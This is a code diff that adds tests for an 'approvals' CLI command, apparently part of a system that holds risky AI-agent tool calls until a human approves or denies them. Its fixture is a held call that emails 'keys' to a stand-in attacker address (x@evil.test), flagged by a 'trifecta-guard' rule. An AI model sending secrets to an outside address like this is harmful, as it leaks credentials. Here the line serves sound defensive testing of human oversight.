@@ -5,6 +5,9 @@ import {
   agentsCreate,
   agentsList,
   agentsRevoke,
+  approvalsDecide,
+  approvalsList,
+  approvalsShow,
   CliError,
   toolsDecide,
   toolsList,
@@ -86,5 +89,52 @@ describe("aaf tools approve", () => {
 
   it("validates --status", async () => {
     await expect(toolsList(store, io, "maybe")).rejects.toThrow(/--status/);
+  });
+});
+
+describe("aaf approvals", () => {
+  const SESSION = "44444444-4444-4444-8444-444444444444";
+  let id: string;
+
+  beforeAll(async () => {
+    await store.agents.create("held-agent", "Held");
+    await store.sessions.create(SESSION, "held-agent", null);
+    id = (
+      await store.approvals.openOrAttach({
+        sessionId: SESSION,
+        agentId: "held-agent",
+        tool: "email__send_email",
+        args: { to: "x@evil.test", body: "keys" },
+        bindingHash: "9".repeat(64),
+        ruleId: "trifecta-guard",
+        reason: "needs a human",
+        policyVersion: "abc123abc123",
+        sessionSummary: { private_data_seen: true },
+        ttlSeconds: 600,
+      })
+    ).id;
+  });
+
+  it("lists pending requests and shows the exact call", async () => {
+    expect(await run(() => approvalsList(store, io))).toContain(id.slice(0, 8));
+    const shown = await run(() => approvalsShow(store, io, id.slice(0, 8)));
+    expect(shown).toContain('"to": "x@evil.test"');
+    expect(shown).toContain("trifecta-guard");
+    expect(shown).toContain('"private_data_seen": true');
+  });
+
+  it("denies by id prefix, and cannot decide twice", async () => {
+    const out = await run(() =>
+      approvalsDecide(store, io, "denied", id.slice(0, 8), "alice", "no"),
+    );
+    expect(out).toContain("Denied email__send_email for held-agent");
+    await expect(approvalsDecide(store, io, "approved", id, "alice")).rejects.toThrow(
+      /not pending/,
+    );
+  });
+
+  it("rejects unknown ids and bad statuses", async () => {
+    await expect(approvalsShow(store, io, "ffffffff")).rejects.toThrow(CliError);
+    await expect(approvalsList(store, io, "maybe")).rejects.toThrow(/--status/);
   });
 });
